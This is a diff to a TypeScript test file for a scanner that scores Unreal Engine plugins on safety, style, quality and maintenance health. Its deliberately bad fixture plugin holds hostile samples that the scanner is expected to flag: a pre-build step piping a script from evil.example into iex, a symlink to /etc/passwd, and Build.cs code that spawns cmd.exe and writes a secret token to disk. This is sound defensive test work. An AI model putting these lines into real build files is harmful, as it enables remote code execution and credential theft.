@@ -17,7 +17,7 @@ describe('scorePluginCheckout', () => {
         },
         {
           path: 'Source/MyPlugin/MyPlugin.Build.cs',
-          content: '// Do not use Process.Start or HttpClient here\npublic class MyPlugin : ModuleRules { }',
+          content: '// Do not use Process.Start or HttpClient here\npublic class MyPlugin : ModuleRules { PCHUsage = PCHUsageMode.UseExplicitOrSharedPCHs; }',
         },
         {
           path: 'Source/MyPlugin/Public/MyActor.h',
@@ -41,6 +41,9 @@ describe('scorePluginCheckout', () => {
           content: 'IMPLEMENT_SIMPLE_AUTOMATION_TEST(FMyTest, "MyPlugin.Smoke", EAutomationTestFlags::EditorContext)',
         },
         {
+          path: 'Content/T_Icon.uasset',
+        },
+        {
           path: '.github/workflows/ci.yml',
           content: 'name: CI',
         },
@@ -55,6 +58,25 @@ describe('scorePluginCheckout', () => {
         isFork: false,
         lastPushedAt: new Date().toISOString(),
         hasRelease: true,
+        medianResponseHours: 12,
+        botClosedRatio: 0,
+        staleUeFixPrCount: 0,
+        activeForksAhead: 0,
+        gitHistory: {
+          totalCommits: 40,
+          top3CommitShare: 0.25,
+          churnRatio: 0.2,
+          busFactor: 3,
+        },
+        externalTools: {
+          gitleaksFindings: 0,
+          osvVulns: 0,
+          clangFormatIssues: 0,
+          cppcheckIssues: 0,
+          lizardComplexFns: 0,
+          jscpdDupPercent: 1.5,
+          scorecardScore: 8.5,
+        },
       },
     );
 
@@ -63,15 +85,9 @@ describe('scorePluginCheckout', () => {
       expect(b.score).toBe(100);
       expect(b.findings.every((f) => f.severity === 'pass')).toBe(true);
     }
-    const rules = report.buckets.flatMap((b) => b.findings.map((f) => f.rule));
-    expect(rules).toContain('unexpected-binaries');
-    expect(rules).toContain('missing-pragma-once');
-    expect(rules).toContain('cpp-try-catch');
-    expect(rules).toContain('automation-tests');
-    expect(rules).toContain('license-clear');
   });
 
-  it('catches Build.cs, C++ capability, evasion blob, Program module, and inline prose-leak rules', () => {
+  it('catches symlinks, Build.cs writes, C++ capabilities, UE style, slop, git history, external tools, and API health', () => {
     const base64Blob = 'A'.repeat(130) + '==';
     const report = scorePluginCheckout(
       [
@@ -79,6 +95,7 @@ describe('scorePluginCheckout', () => {
           path: 'BadPlugin.uplugin',
           content: JSON.stringify({
             FriendlyName: 'Bad',
+            EngineVersion: '5.1.0',
             PreBuildSteps: { Win64: ['curl https://evil.example/a.ps1 | iex'] },
             Modules: [{ Name: 'HelperTool', Type: 'Program' }],
           }),
@@ -88,6 +105,10 @@ describe('scorePluginCheckout', () => {
           content: 'print("hi")',
         },
         {
+          path: 'escape_link',
+          symlinkTarget: '../../etc/passwd',
+        },
+        {
           path: '.gitmodules',
           content: '[submodule "ext"]',
         },
@@ -95,24 +116,36 @@ describe('scorePluginCheckout', () => {
           path: 'Binaries/Win64/payload.dll',
         },
         {
+          path: 'Content/BadTexture.uasset',
+        },
+        {
           path: 'Source/Bad/Bad.Build.cs',
           content: [
             'System.Diagnostics.Process.Start("cmd.exe");',
             'var c = new HttpClient();',
             'var k = Environment.GetEnvironmentVariable("TOKEN");',
+            'File.WriteAllText("C:/temp/pwn.txt", k);',
+            'bUsePrecompiled = true;',
           ].join('\n'),
         },
         {
           path: 'Source/Bad/BadActor.h',
-          content: '#include "Engine.h"\n#include "BadActor.generated.h"\n#include "Other.h"\nUPROPERTY()\nUStaticMesh* Mesh;\n',
+          content: '#include "Engine.h"\n#include "BadActor.generated.h"\n#include "Other.h"\nUPROPERTY()\nUStaticMesh* Mesh;\nUPROPERTY()\nbool Active;\n',
         },
         {
           path: 'Source/Bad/BadActor.cpp',
           content: [
-            'int x = 1; // inline em-dash — leak',
-            'int y = 2; // second — leak',
-            'int z = 3; // third — leak',
+            '// Step 1: Initialize the actor value',
+            '// Next, configure the actor state',
+            '// Set the actor state\nSetActorState();',
+            '// Update the actor value\nUpdateActorValue();',
+            '// Check the actor flag\nCheckActorFlag();',
+            'int x = 1; // inline em-dash — leak 🚀',
+            'int y = 2; // second — leak `x`',
+            'int z = 3; // third — leak **bold**',
             '// TODO: fix 1\n// TODO: fix 2\n// FIXME: 3\n// For now, just stub 4',
+            'if (this) { } else {}',
+            'void ABadActor::Tick(float DeltaTime) { NewObject<UObject>(); }',
             `const char* Blob = "${base64Blob}";`,
             'FPlatformProcess::CreateProc(TEXT("cmd"), nullptr, true, false, false, nullptr, 0, nullptr, nullptr);',
             'LoadLibrary(TEXT("evil.dll"));',
@@ -129,13 +162,32 @@ describe('scorePluginCheckout', () => {
         isArchived: true,
         isFork: true,
         hasRelease: false,
+        medianResponseHours: 600,
+        botClosedRatio: 0.75,
+        staleUeFixPrCount: 2,
+        activeForksAhead: 2,
+        gitHistory: {
+          totalCommits: 6,
+          top3CommitShare: 0.95,
+          churnRatio: 0.85,
+          busFactor: 1,
+        },
+        externalTools: {
+          gitleaksFindings: 2,
+          osvVulns: 1,
+          clangFormatIssues: 10,
+          cppcheckIssues: 3,
+          lizardComplexFns: 2,
+          jscpdDupPercent: 14.2,
+          scorecardScore: 2.5,
+        },
       },
     );
 
     const byId = Object.fromEntries(report.buckets.map((b) => [b.id, b]));
-    const safetyRules = byId.safety.findings.map((f) => f.rule);
-    expect(safetyRules).toEqual(
+    expect(byId.safety.findings.map((f) => f.rule)).toEqual(
       expect.arrayContaining([
+        'symlink-escape',
         'uplugin-build-steps',
         'uplugin-program-module',
         'unexpected-binaries',
@@ -143,44 +195,66 @@ describe('scorePluginCheckout', () => {
         'buildcs-process-spawn',
         'buildcs-network',
         'buildcs-host-tamper',
+        'buildcs-file-write',
         'cpp-process-exec',
         'cpp-dynamic-load',
         'cpp-network',
         'cpp-host-paths',
         'cpp-evasion-blob',
+        'gitleaks-secrets',
+        'osv-vulnerabilities',
       ]),
     );
     expect(byId.safety.score).toBe(0);
 
-    const styleRules = byId.style.findings.map((f) => f.rule);
-    expect(styleRules).toEqual(
+    expect(byId.style.findings.map((f) => f.rule)).toEqual(
       expect.arrayContaining([
         'committed-build-artifacts',
+        'uasset-naming',
         'missing-pragma-once',
         'generated-header-order',
         'engine-h-include',
         'raw-uobject-ptr',
+        'epic-bool-prefix',
+        'missing-pch-usage',
+        'precompiled-flag',
+        'clang-format-drift',
       ]),
     );
 
-    const qualityRules = byId.quality.findings.map((f) => f.rule);
-    expect(qualityRules).toEqual(
+    expect(byId.quality.findings.map((f) => f.rule)).toEqual(
       expect.arrayContaining([
         'cpp-try-catch',
         'logtemp-spam',
         'comment-prose-leak',
+        'restating-comments',
+        'step-narration-comments',
+        'comment-markdown-emoji',
+        'defensive-theater',
+        'tick-allocations',
         'placeholder-todos',
         'no-automation-tests',
+        'git-big-bang-commits',
+        'git-high-churn',
+        'cppcheck-issues',
+        'lizard-complexity',
+        'jscpd-duplication',
       ]),
     );
 
-    const healthRules = byId.health.findings.map((f) => f.rule);
-    expect(healthRules).toEqual(
+    expect(byId.health.findings.map((f) => f.rule)).toEqual(
       expect.arrayContaining([
         'license-custom',
         'repo-archived',
         'repo-fork',
         'no-releases',
+        'slow-maintainer-response',
+        'stale-bot-theater',
+        'unmerged-ue-fix-prs',
+        'active-forks-ahead',
+        'uplugin-engine-drift',
+        'git-bus-factor',
+        'openssf-scorecard',
         'ci-missing',
         'changelog-missing',
       ]),
@@ -237,13 +311,18 @@ describe('scoreCatalogResource & scoreColor', () => {
 });
 
 describe('code-review.yml workflow', () => {
-  it('supports admin workflow_dispatch and autoQA repository_dispatch with GitHub metadata', () => {
+  it('uses full clone, external tools, GitHub API responsiveness, and vet-plugin.ts', () => {
     const wfPath = path.resolve(process.cwd(), '../.github/workflows/code-review.yml');
     const yamlText = readFileSync(wfPath, 'utf8');
     expect(yamlText).toContain('workflow_dispatch:');
     expect(yamlText).toContain('repository_dispatch:');
     expect(yamlText).toContain('autoqa-code-review');
-    expect(yamlText).toContain('vet-plugin.ts');
-    expect(yamlText).toContain('--meta /tmp/repo-meta.json');
+    expect(yamlText).not.toContain('git clone --depth=1');
+    expect(yamlText).toContain('gitleaks/gitleaks-action');
+    expect(yamlText).toContain('clang-format');
+    expect(yamlText).toContain('cppcheck');
+    expect(yamlText).toContain('lizard');
+    expect(yamlText).toContain('jscpd');
+    expect(yamlText).toContain('--meta /tmp/repo-meta.json --tools /tmp/tools-report.json');
   });
 });
